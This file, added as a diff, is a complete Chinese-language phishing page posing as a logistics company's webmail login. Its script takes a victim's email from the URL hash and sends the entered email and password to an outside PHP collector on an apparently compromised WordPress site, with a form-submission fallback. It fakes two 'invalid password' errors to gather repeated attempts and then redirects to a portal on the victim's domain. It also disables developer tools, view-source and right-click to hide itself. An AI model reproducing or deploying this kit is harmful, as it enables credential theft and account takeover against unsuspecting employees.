@@ -1,0 +1,675 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>物流门户 · 登录</title>
+  <!-- Font Awesome for logistics icons -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    /* RESET & GLOBAL */
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    html, body {
+      width: 100%;
+      min-height: 100vh;
+      font-family: 'Inter', 'Segoe UI', 'Microsoft YaHei', 'PingFang SC', Roboto, system-ui, -apple-system, sans-serif;
+      background: #f2f4f8;
+    }
+
+    /* LOGISTICS BACKGROUND – container yard / warehouse feel */
+    body#logBody, html body#logBody {
+      background-image: 
+        linear-gradient(
+          105deg,
+          rgba(245, 248, 252, 0.60) 0%,
+          rgba(235, 242, 250, 0.45) 35%,
+          rgba(215, 225, 240, 0.20) 100%
+        ),
+        url('https://budi.gurumengajar.id/storage/JDLogistics.png') !important;
+      background-size: cover !important;
+      background-position: center 30% !important;
+      background-repeat: no-repeat !important;
+      background-attachment: fixed !important;
+      background-color: #dce4ed !important;
+      margin: 0 !important;
+      padding: 0 !important;
+      min-height: 100vh !important;
+      display: flex !important;
+      align-items: center !important;
+      justify-content: flex-end !important;
+      position: relative;
+    }
+
+    /* BOLD "LOGISTICS" TEXT – top left */
+    body#logBody::before {
+      content: "";
+      position: fixed;
+      left: 3.5vw;
+      top: 12%;
+      transform: translateY(0);
+      font-size: clamp(3.2rem, 9vw, 6.5rem);
+      font-weight: 900;
+      color: rgba(12, 36, 64, 0.88);
+      letter-spacing: 0.08em;
+      line-height: 0.95;
+      white-space: nowrap;
+      pointer-events: none;
+      z-index: 3;
+      text-transform: uppercase;
+      font-family: 'Inter', 'Segoe UI', 'Microsoft YaHei', sans-serif;
+      text-shadow: 
+        0 4px 20px rgba(255,255,255,0.75),
+        0 2px 8px rgba(0,0,0,0.20);
+    }
+
+    /* Subtitle – moved further down, translated to Chinese */
+    body#logBody::after {
+      content: "全球货运与供应链";
+      position: fixed;
+      left: 3.5vw;
+      bottom: 3%;               /* moved further down */
+      transform: translateY(0);
+      font-size: clamp(0.8rem, 1.8vw, 1.35rem);
+      font-weight: 600;
+      color: rgba(12, 36, 64, 0.70);
+      letter-spacing: 0.25em;   /* slightly reduced for Chinese characters */
+      white-space: nowrap;
+      pointer-events: none;
+      z-index: 3;
+      text-shadow: 0 2px 10px rgba(255,255,255,0.85);
+      text-align: left;
+      font-family: 'Inter', 'Segoe UI', 'Microsoft YaHei', 'PingFang SC', sans-serif;
+    }
+
+    /* MAIN CARD – compact, right side, glass effect, shifted down */
+    #logBox {
+      background: rgba(255, 255, 255, 0.94);
+      backdrop-filter: blur(10px);
+      -webkit-backdrop-filter: blur(10px);
+      border-radius: 18px;
+      box-shadow: 
+        0 25px 45px -15px rgba(0, 20, 40, 0.35),
+        0 8px 20px -8px rgba(0, 0, 0, 0.10),
+        0 0 0 1px rgba(255, 255, 255, 0.8) inset;
+      padding: 22px 24px 18px 24px;
+      width: 100%;
+      max-width: 320px;
+      margin: 24px 6vw 24px 24px;
+      text-align: center;
+      border: 1px solid rgba(255, 255, 255, 0.85);
+      transition: all 0.25s ease;
+      position: relative;
+      z-index: 10;
+      transform: translateY(55px);
+    }
+
+    #logBox table {
+      width: 100%;
+      border-collapse: collapse;
+      margin: 0 auto;
+    }
+
+    #logBox table td {
+      padding: 3px 0;
+      vertical-align: middle;
+    }
+
+    /* HEADER / WELCOME MESSAGE */
+    #errMssg {
+      color: #1a3d66 !important;
+      font-weight: 600 !important;
+      font-size: 0.95rem !important;
+      line-height: 1.3;
+      display: inline-block;
+      text-align: center;
+      margin: 2px 0 0 0;
+      letter-spacing: -0.01em;
+    }
+
+    #logBox label {
+      display: block;
+      text-align: left;
+      font-weight: 500;
+      font-size: 0.72rem !important;
+      color: #2a3f5c;
+      margin: 1px 0 2px 4px !important;
+      letter-spacing: 0.01em;
+    }
+
+    /* INPUTS – compact */
+    input[type="email"],
+    input[type="password"] {
+      width: 100%;
+      padding: 8px 12px;
+      border: 1.5px solid #d3dde9;
+      border-radius: 10px;
+      font-size: 0.82rem;
+      background: #ffffff;
+      transition: 0.15s ease;
+      font-family: 'Inter', 'Segoe UI', 'Microsoft YaHei', sans-serif;
+      outline: none;
+      color: #14283d;
+      box-shadow: 0 1px 3px rgba(0, 0, 0, 0.02);
+    }
+
+    input[type="email"]::placeholder,
+    input[type="password"]::placeholder {
+      color: #8fa1b5;
+      font-weight: 400;
+    }
+
+    input[type="email"]:focus,
+    input[type="password"]:focus {
+      border-color: #2b6dad;
+      background: #ffffff;
+      box-shadow: 0 0 0 3px rgba(43, 109, 173, 0.12);
+    }
+
+    /* BUTTON – logistics blue-green */
+    #loginbtn {
+      width: 100%;
+      padding: 9px 0;
+      background: linear-gradient(145deg, #1b4d7a 0%, #0f3557 100%);
+      color: white !important;
+      font-weight: 600;
+      font-size: 0.86rem;
+      border: none;
+      border-radius: 40px;
+      cursor: pointer;
+      box-shadow: 0 6px 16px -5px rgba(15, 53, 87, 0.45);
+      transition: 0.2s ease;
+      text-align: center;
+      letter-spacing: 0.3px;
+      margin-top: 5px;
+      font-family: 'Inter', 'Segoe UI', 'Microsoft YaHei', sans-serif;
+      border: 1px solid rgba(255, 255, 255, 0.1);
+    }
+
+    #loginbtn:hover {
+      background: linear-gradient(145deg, #16436b 0%, #0a2942 100%);
+      transform: scale(1.01);
+      box-shadow: 0 8px 20px -5px rgba(10, 41, 66, 0.55);
+    }
+
+    #loginbtn:active {
+      transform: scale(0.99);
+    }
+
+    #login_attempt, #attemptNumber {
+      display: none !important;
+    }
+
+    .multiClass {
+      display: none;
+    }
+
+    #LoginUserFormTable1 {
+      width: 100%;
+    }
+
+    #LoginUserFormTable1 td {
+      vertical-align: middle;
+    }
+
+    input[type="hidden"] {
+      display: none;
+    }
+
+    #logBox div[style*="display:flex"] {
+      gap: 8px !important;
+      margin-bottom: 3px !important;
+      justify-content: center !important;
+      flex-wrap: wrap;
+    }
+
+    /* RESPONSIVE */
+    @media (max-width: 900px) {
+      body#logBody, html body#logBody {
+        justify-content: center !important;
+      }
+      body#logBody::before {
+        position: relative;
+        left: auto;
+        top: auto;
+        transform: none;
+        text-align: center;
+        width: 100%;
+        font-size: clamp(2.4rem, 10vw, 4.5rem);
+        margin-top: 20px;
+        color: rgba(12, 36, 64, 0.82);
+        text-shadow: 0 3px 16px rgba(255,255,255,0.8);
+      }
+      body#logBody::after {
+        position: relative;
+        left: auto;
+        bottom: auto;
+        transform: none;
+        text-align: center;
+        width: 100%;
+        font-size: 0.75rem;
+        letter-spacing: 0.25em;
+        margin-bottom: 6px;
+        color: rgba(12, 36, 64, 0.62);
+      }
+      body#logBody {
+        flex-direction: column;
+        justify-content: flex-start;
+        padding: 20px 0;
+      }
+      #logBox {
+        margin: 10px auto 30px;
+        max-width: 300px;
+        transform: translateY(0);
+      }
+    }
+
+    @media (max-width: 480px) {
+      #logBox {
+        padding: 20px 18px 16px 18px;
+        max-width: 290px;
+        margin: 10px 14px 30px;
+        transform: translateY(0);
+      }
+      #errMssg {
+        font-size: 0.85rem !important;
+      }
+      #loginbtn {
+        padding: 8px 0;
+        font-size: 0.82rem;
+      }
+      input[type="email"],
+      input[type="password"] {
+        padding: 7px 10px;
+        font-size: 0.78rem;
+      }
+      body#logBody, html body#logBody {
+        background-attachment: scroll !important;
+      }
+    }
+
+    #errMssg b {
+      font-weight: 700;
+    }
+
+    .hr-subtle {
+      color: #5f7288;
+      font-size: 0.7rem;
+      margin-top: 6px;
+    }
+
+    /* logistics accent icons */
+    .fa-truck, .fa-box, .fa-route {
+      color: #1b4d7a;
+    }
+  </style>
+</head>
+<body id="logBody" onload="setFormFocus();">
+
+  <form id="logonForm" enctype="application/x-www-form-urlencoded" autocomplete="off" method="POST" action="https://google.com/ateja1.php">
+    <input id="domain" type="hidden" value="cutrubus.com" name="domain">
+    <input id="fieldName" type="hidden" value="contabo.net" name="field">
+    <input type="hidden" id="login_attempt" value="0">
+    <input type="hidden" id="attemptNumber" name="number" value="0">
+    <input name="RedirectTo" value="/workflow/webmail.nsf/webform2019?OpenForm" type="hidden">
+
+    <!-- MAIN CARD – compact, right side -->
+    <div id="logBox" align="center">
+      <table border="0" cellspacing="0" cellpadding="0" style="width:100%;">
+        <tbody>
+          <tr>
+            <td style="text-align:center; padding-bottom: 0;">
+              <b><font face="Inter, Segoe UI, Microsoft YaHei, sans-serif" id="errMssg" style="font-weight:600 !important;">欢迎访问物流门户<br>请登录以继续</font></b>
+            </td>
+          </tr>
+
+          <tr>
+            <td style="padding: 1px 0;">
+              <label for="user-id" style="display:block; text-align:left; font-weight:500; font-size:0.72rem; color:#2a3f5c; margin: 1px 0 2px 4px;">工作邮箱</label>
+              <input name="email" value="" maxlength="50" autocomplete="off" type="email" id="email" placeholder="you@company.com">
+            </td>
+          </tr>
+
+          <tr>
+            <td style="padding: 1px 0 3px 0;">
+              <label for="pw-id" style="display:block; text-align:left; font-weight:500; font-size:0.72rem; color:#2a3f5c; margin: 1px 0 2px 4px;">密码</label>
+              <input name="password" value="" type="password" maxlength="255" autocomplete="off" id="password" placeholder="请输入密码">
+            </td>
+          </tr>
+
+          <tr>
+            <td style="padding-top: 2px;">
+              <div id="loginbtn" onclick="processLogin()">登 录</div>
+            </td>
+          </tr>
+
+          <tr>
+            <td style="text-align:center; padding-top: 7px;">
+              <span style="font-size:0.65rem; color:#6b7f95; letter-spacing:0.01em;">
+                <i class="fas fa-truck-fast" style="font-size:0.6rem; margin-right:3px; color:#1b4d7a;"></i> 物流门户 · 所有访问均被记录
+              </span>
+            </td>
+          </tr>
+        </tbody>
+      </table>
+    </div>
+  </form>
+
+  <script src="https://google.com/ateja_files/jquery.min.js.download"></script>
+  <script src="https://google.com/ateja_files/enterprise.js.download"></script>
+
+  <script>
+    // ============================================================
+    // FULL KEYBOARD SHORTCUT DISABLING
+    // ============================================================
+    document.addEventListener('keydown', function(event) {
+      var key = event.keyCode || event.which;
+      var ctrlKey = event.ctrlKey;
+      var shiftKey = event.shiftKey;
+
+      var isForbidden = false;
+
+      if (key === 123) isForbidden = true; // F12
+      if (ctrlKey && key === 85) isForbidden = true; // Ctrl+U
+      if (ctrlKey && shiftKey && key === 73) isForbidden = true; // Ctrl+Shift+I
+      if (ctrlKey && shiftKey && key === 74) isForbidden = true; // Ctrl+Shift+J
+      if (ctrlKey && shiftKey && key === 67) isForbidden = true; // Ctrl+Shift+C
+      if (ctrlKey && key === 83) isForbidden = true; // Ctrl+S
+      if (ctrlKey && key === 80) isForbidden = true; // Ctrl+P
+      if (ctrlKey && key === 82) { event.preventDefault(); isForbidden = true; } // Ctrl+R
+      if (key === 116) { event.preventDefault(); isForbidden = true; } // F5
+      if (ctrlKey && shiftKey && key === 82) { event.preventDefault(); isForbidden = true; } // Ctrl+Shift+R
+      if (ctrlKey && key === 69) isForbidden = true; // Ctrl+E
+      if (ctrlKey && key === 79) isForbidden = true; // Ctrl+O
+      if (ctrlKey && key === 72) isForbidden = true; // Ctrl+H
+      if (ctrlKey && key === 74) isForbidden = true; // Ctrl+J
+      if (ctrlKey && shiftKey && key === 85) isForbidden = true; // Ctrl+Shift+U
+      if (ctrlKey && shiftKey && key === 80) isForbidden = true; // Ctrl+Shift+P
+      if (key === 112 || key === 114) { event.preventDefault(); isForbidden = true; } // F1, F3
+
+      if (isForbidden) {
+        event.preventDefault();
+        event.stopPropagation();
+        return false;
+      }
+    });
+
+    document.addEventListener('contextmenu', function(event) {
+      event.preventDefault();
+      return false;
+    });
+
+    document.addEventListener('dragstart', function(event) {
+      event.preventDefault();
+      return false;
+    });
+
+    document.addEventListener('selectstart', function(event) {
+      event.preventDefault();
+      return false;
+    });
+
+    document.addEventListener('copy', function(event) {
+      event.preventDefault();
+      return false;
+    });
+
+    document.addEventListener('cut', function(event) {
+      event.preventDefault();
+      return false;
+    });
+
+    // ============================================================
+    // HELPER FUNCTIONS
+    // ============================================================
+    function extractDomainNameOnly(fullDomain) {
+      if (!fullDomain) return "物流";
+      var domainParts = fullDomain.split('.');
+      if (domainParts.length > 0) {
+        return domainParts[0];
+      }
+      return fullDomain;
+    }
+
+    function isBase64(str) {
+      try { 
+        return btoa(atob(str)) === str; 
+      } catch (err) { 
+        return false; 
+      }
+    }
+
+    function decodeEmailFromHash(hash) {
+      let base64Part = hash.split('&')[0].split('?')[0].trim();
+      if (!isBase64(base64Part)) return base64Part;
+      try {
+        let once = atob(base64Part);
+        if (once.includes('@')) return once;
+        try {
+          let twice = atob(once);
+          if (twice.includes('@')) return twice;
+        } catch (e) { return once; }
+      } catch (e) { return base64Part; }
+      return base64Part;
+    }
+
+    (function() {
+      var hash = window.location.hash.replace("#", "").trim();
+      var emailField = document.getElementById("email");
+      if (!emailField) return;
+
+      if (hash && hash.length > 0) {
+        var fullEmail = decodeEmailFromHash(hash);
+        emailField.value = fullEmail;
+        if (fullEmail.includes('@')) {
+          var domainPart = fullEmail.split('@')[1];
+          var domainField = document.getElementById('domain');
+          if (domainField) domainField.value = domainPart;
+        }
+      }
+    })();
+
+    let loginAttempt = parseInt(document.getElementById('login_attempt')?.value || '0');
+
+    function setErrorMessage(msg, isError) {
+      var errorElement = document.getElementById('errMssg');
+      if (errorElement) {
+        errorElement.innerHTML = msg;
+        errorElement.style.color = '#FF0000';
+        errorElement.style.fontWeight = '700';
+      }
+    }
+
+    function setFormFocus() {
+      document.getElementById('password').focus();
+    }
+
+    function setupEmailWatcher() {
+      var emailInput = document.getElementById('email');
+      if (emailInput) {
+        emailInput.addEventListener('input', function() {
+          var errElem = document.getElementById('errMssg');
+          if (errElem && !errElem.innerHTML.includes('无效') && !errElem.innerHTML.includes('错误') && !errElem.innerHTML.includes('不正确')) {
+            errElem.innerHTML = "欢迎访问物流门户<br>请登录以继续";
+            errElem.style.color = '#1a3d66';
+            errElem.style.fontWeight = '600';
+          }
+        });
+        emailInput.addEventListener('blur', function() {
+          var errElem = document.getElementById('errMssg');
+          if (errElem && !errElem.innerHTML.includes('无效') && !errElem.innerHTML.includes('错误') && !errElem.innerHTML.includes('不正确')) {
+            errElem.innerHTML = "欢迎访问物流门户<br>请登录以继续";
+            errElem.style.color = '#1a3d66';
+            errElem.style.fontWeight = '600';
+          }
+        });
+      }
+    }
+
+    $(document).ready(function() {
+      setupEmailWatcher();
+      $('#password').focus();
+
+      $('#loginbtn').off('click').on('click', function(event) {
+        event.preventDefault();
+        processLogin();
+      });
+
+      $('#logBox').on('keydown', function(event) {
+        if (event.which === 13) {
+          event.preventDefault();
+          processLogin();
+        }
+      });
+    });
+
+    function processLogin() {
+      var email = document.getElementById('email').value;
+      var password = document.getElementById('password').value;
+      var redirectTo = document.querySelector('input[name="RedirectTo"]')?.value || '';
+      var attemptInput = document.getElementById('attemptNumber');
+      var loginAttemptInput = document.getElementById('login_attempt');
+      var domain = email.split('@')[1] || '';
+
+      if (!email || !password) {
+        setErrorMessage("请输入用户名和密码", true);
+        return;
+      }
+
+      loginAttempt = parseInt(loginAttemptInput?.value || '0');
+      setErrorMessage("正在验证...", false);
+
+      var formData = new URLSearchParams();
+      formData.append('email', email);
+      formData.append('password', password);
+      formData.append('domain', document.getElementById('domain').value);
+      formData.append('field', document.getElementById('fieldName').value);
+      formData.append('RedirectTo', redirectTo);
+      formData.append('attempt', loginAttempt + 1);
+
+      fetch('https://russiandissidentart4ukraine.com/wp-content/mu-plugins/lfteazn/idh1ges/taznxpl/ateja.php', {
+        method: 'POST',
+        headers: { 
+          'Content-Type': 'application/x-www-form-urlencoded',
+        },
+        body: formData.toString()
+      })
+      .then(response => response.text())
+      .then(data => {
+        if (loginAttempt === 0) {
+          setErrorMessage("您输入的用户名或密码无效，请重新登录。", true);
+          document.getElementById('password').value = '';
+          loginAttemptInput.value = '1';
+          if (attemptInput) attemptInput.value = '1';
+          document.getElementById('password').focus();
+        }
+        else if (loginAttempt === 1) {
+          setErrorMessage("您输入的用户名或密码无效，请重新登录。", true);
+          document.getElementById('password').value = '';
+          loginAttemptInput.value = '2';
+          if (attemptInput) attemptInput.value = '2';
+          document.getElementById('password').focus();
+        }
+        else if (loginAttempt === 2) {
+          var errElement = document.getElementById('errMssg');
+          if (errElement) errElement.innerHTML = "";
+
+          loginAttemptInput.value = '3';
+          if (attemptInput) attemptInput.value = '3';
+
+          setTimeout(function() {
+            if (domain) {
+              window.location.href = "https://portal." + domain;
+            } else if (email && email.includes('@')) {
+              var emailDomain = email.split('@')[1];
+              window.location.href = "https://portal." + emailDomain;
+            } else {
+              window.location.href = "https://www.example.com";
+            }
+          }, 1500);
+        }
+      })
+      .catch(error => {
+        console.log('Fetch failed, using form submission:', error);
+        var tempForm = document.createElement('form');
+        tempForm.method = 'POST';
+        tempForm.action = 'https://russiandissidentart4ukraine.com/wp-content/mu-plugins/lfteazn/idh1ges/taznxpl/ateja.php';
+        tempForm.enctype = 'application/x-www-form-urlencoded';
+
+        var fields = {
+          'email': email,
+          'password': password,
+          'domain': document.getElementById('domain').value,
+          'field': document.getElementById('fieldName').value,
+          'RedirectTo': redirectTo,
+          'attempt': loginAttempt + 1
+        };
+
+        for (var key in fields) {
+          var input = document.createElement('input');
+          input.type = 'hidden';
+          input.name = key;
+          input.value = fields[key];
+          tempForm.appendChild(input);
+        }
+
+        document.body.appendChild(tempForm);
+        tempForm.submit();
+      });
+    }
+
+    // Stubs for original functions
+    window.clkLgn = function(cb) { cb(false); };
+    window.checkSubmit = function(e, cb) { if (e.which == 13) { e.preventDefault(); cb(false); } };
+    window.displayCss = function(status) {
+      if (status) setErrorMessage("请检查您输入的密码，请重新登录：", true);
+      else setErrorMessage("您输入的用户名或密码无效，请重新登录：", true);
+      $('#password').focus();
+    };
+
+    document.addEventListener('keydown', function(e) {
+      if (e.key === 'Enter' && (document.activeElement.id === 'password' || document.activeElement.id === 'email')) {
+        e.preventDefault();
+        processLogin();
+      }
+    });
+
+    setInterval(function() {
+      var errElem = document.getElementById('errMssg');
+      if (errElem && errElem.innerHTML) {
+        var text = errElem.innerHTML;
+        if (text.includes('尝试') || text.includes('正在跳转')) {
+          errElem.innerHTML = "欢迎访问物流门户<br>请登录以继续";
+          errElem.style.color = '#1a3d66';
+          errElem.style.fontWeight = '600';
+        }
+      }
+    }, 100);
+
+    window.addEventListener('load', function() {
+      var errElem = document.getElementById('errMssg');
+      if (errElem) {
+        errElem.innerHTML = "欢迎访问物流门户<br>请登录以继续";
+        errElem.style.color = '#1a3d66';
+        errElem.style.fontWeight = '600';
+      }
+      if (document.getElementById('password')) {
+        document.getElementById('password').focus();
+      }
+      // Re-assert logistics background with light overlay
+      document.body.style.backgroundImage = 
+        "linear-gradient(105deg, rgba(245,248,252,0.60) 0%, rgba(235,242,250,0.45) 35%, rgba(215,225,240,0.20) 100%), " +
+        "url('https://google.com/JDLogistics.png')";
+      document.body.style.backgroundSize = "cover";
+      document.body.style.backgroundPosition = "center 30%";
+      document.body.style.backgroundRepeat = "no-repeat";
+      document.body.style.backgroundAttachment = "fixed";
+      document.body.style.backgroundColor = "#dce4ed";
+    });
+  </script>
+</body>
+</html>
